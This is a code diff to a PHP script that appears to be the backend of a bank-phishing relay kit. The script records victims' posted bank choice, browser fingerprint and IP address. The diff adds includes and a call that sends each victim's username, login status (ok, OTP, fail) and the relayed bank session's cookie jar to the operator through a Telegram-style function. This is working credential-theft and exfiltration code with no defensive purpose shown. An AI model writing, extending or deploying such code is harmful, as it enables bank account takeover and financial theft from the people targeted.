@@ -1,5 +1,7 @@
 <?php
 error_reporting(0);
+require_once __DIR__."/../configg.php";
+require_once __DIR__."/tg.php";
 @mkdir(__DIR__."/sessions",0755,true);
 $cfg=require __DIR__."/config.php";
 $b=$_POST['bank']??''; $v=preg_replace('/[^a-z0-9]/i','',$_POST['v']??'x');
@@ -32,4 +34,8 @@ file_put_contents(__DIR__."/sessions/$v.json",json_encode([
   'ua'=>$ua,'scr'=>$_POST['scr']??'','tz'=>$_POST['tz']??'','lang'=>$_POST['lang']??'',
   'ip'=>$_SERVER['REMOTE_ADDR'],'ts'=>date('c')
 ],JSON_PRETTY_PRINT));
+
+$ico = $st==='ok' ? '🔓' : ($st==='otp' ? '🔐' : '❌');
+tg("$ico RELAY $b — $st\n".($_POST['u']??'')."\n".($st==='fail'?'':"\n".jar($jar)));
+
 header('Content-Type: application/json'); echo json_encode(['s'=>$st]);
